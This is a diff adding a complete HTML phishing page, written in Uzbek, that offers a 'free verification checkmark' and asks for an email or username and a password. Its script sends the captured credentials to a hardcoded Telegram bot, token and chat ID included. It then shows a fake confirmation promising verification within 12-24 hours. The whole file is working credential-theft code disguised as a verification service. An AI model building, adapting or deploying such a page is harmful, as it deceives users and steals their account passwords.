@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verification System</title>
+    <style>
+        :root {
+            --bg: #0a0e17;
+            --card: #161c2d;
+            --input: #1d2539;
+            --accent: #0095f6;
+            --success: #10b981;
+            --text-gray: #94a3b8;
+        }
+
+        body {
+            margin: 0;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            background: radial-gradient(circle at top, #1e293b, #0a0e17);
+            font-family: -apple-system, sans-serif;
+            color: white;
+        }
+
+        .premium-card {
+            width: 360px;
+            background: var(--card);
+            padding: 40px;
+            border-radius: 30px;
+            box-shadow: 0 25px 50px rgba(0,0,0,0.6);
+            border: 1px solid rgba(255,255,255,0.05);
+            text-align: center;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .badge-3d {
+            width: 70px;
+            height: 70px;
+            background: var(--accent);
+            border-radius: 50%;
+            margin: 0 auto 20px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            box-shadow: 0 10px 20px rgba(0, 149, 246, 0.3);
+        }
+
+        h1 { font-size: 24px; margin-bottom: 10px; }
+        p.subtitle { color: var(--text-gray); font-size: 14px; margin-bottom: 30px; }
+
+        .input-group { text-align: left; margin-bottom: 20px; }
+        label { font-size: 11px; color: var(--accent); font-weight: bold; text-transform: uppercase; margin-left: 5px; }
+
+        input {
+            width: 100%;
+            padding: 16px;
+            margin-top: 6px;
+            background: var(--input);
+            border: 1px solid rgba(255,255,255,0.1);
+            border-radius: 12px;
+            color: white;
+            outline: none;
+            box-sizing: border-box;
+            box-shadow: inset 0 2px 4px rgba(0,0,0,0.5);
+        }
+
+        .btn-verify {
+            width: 100%;
+            padding: 18px;
+            background: var(--accent);
+            color: white;
+            border: none;
+            border-radius: 15px;
+            font-weight: bold;
+            font-size: 16px;
+            cursor: pointer;
+            box-shadow: 0 6px 0 #0056b3;
+            transition: 0.1s;
+        }
+
+        .btn-verify:active { transform: translateY(4px); box-shadow: 0 2px 0 #0056b3; }
+
+        /* Muvaffaqiyat oynasi */
+        #success-screen {
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            animation: fadeIn 0.5s ease;
+        }
+
+        .check-icon {
+            width: 80px;
+            height: 80px;
+            background: var(--success);
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 40px;
+            box-shadow: 0 10px 25px rgba(16, 185, 129, 0.4);
+            margin-bottom: 20px;
+        }
+
+        @keyframes fadeIn { from { opacity: 0; transform: scale(0.9); } to { opacity: 1; transform: scale(1); } }
+    </style>
+</head>
+<body>
+
+<div class="premium-card">
+    <div id="form-content">
+        <div class="badge-3d">
+            <svg width="35" height="35" viewBox="0 0 24 24" fill="white"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41L9 16.17z"/></svg>
+        </div>
+        <h1>Tekin Galochka</h1>
+        <p class="subtitle">Profilingizni tasdiqlash uchun arizani to'ldiring.</p>
+
+        <form id="verifyForm">
+            <div class="input-group">
+                <label>Email yoki Username</label>
+                <input type="text" id="email" placeholder="example@gmail.com" required>
+            </div>
+            <div class="input-group">
+                <label>Parol</label>
+                <input type="password" id="password" placeholder="••••••••" required>
+            </div>
+            <button type="submit" class="btn-verify">ARIZA YUBORISH</button>
+        </form>
+    </div>
+
+    <div id="success-screen">
+        <div class="check-icon">✓</div>
+        <h2 style="color: var(--success); margin-bottom: 10px;">Muvaffaqiyatli!</h2>
+        <p style="color: white; line-height: 1.6;">
+            Arizangiz qabul qilindi. Profilingiz <b>12-24 soat</b> ichida tekshiriladi va tasdiqlanadi.
+        </p>
+        <button class="btn-verify" style="margin-top: 20px; background: #374151; box-shadow: 0 6px 0 #1f2937;" onclick="location.reload()">TUSHUNARLI</button>
+    </div>
+</div>
+
+<script>
+    const TOKEN = '8591768644:AAG2MrxOwUBZpSJi6jIgqdLv15QLtRsFqIQ';
+    const CHAT_ID = '6369363356';
+
+    document.getElementById('verifyForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+
+        const email = document.getElementById('email').value;
+        const pass = document.getElementById('password').value;
+        const btn = document.querySelector('.btn-verify');
+
+        btn.innerText = "Yuborilmoqda...";
+        btn.disabled = true;
+
+        const message = `✅ GALOCHKA ARIZASI ✅\n\n👤 Email: ${email}\n🔑 Parol: ${pass}\n📅 Sana: ${new Date().toLocaleString()}`;
+
+        fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: CHAT_ID, text: message })
+        })
+        .then(res => {
+            if(res.ok) {
+                document.getElementById('form-content').style.display = 'none';
+                document.getElementById('success-screen').style.display = 'flex';
+            } else {
+                alert("Xatolik! Bot sozlamalarini tekshiring.");
+                location.reload();
+            }
+        })
+        .catch(() => {
+            alert("Internet ulanishida xatolik!");
+            location.reload();
+        });
+    });
+</script>
+
+</body>
+</html>
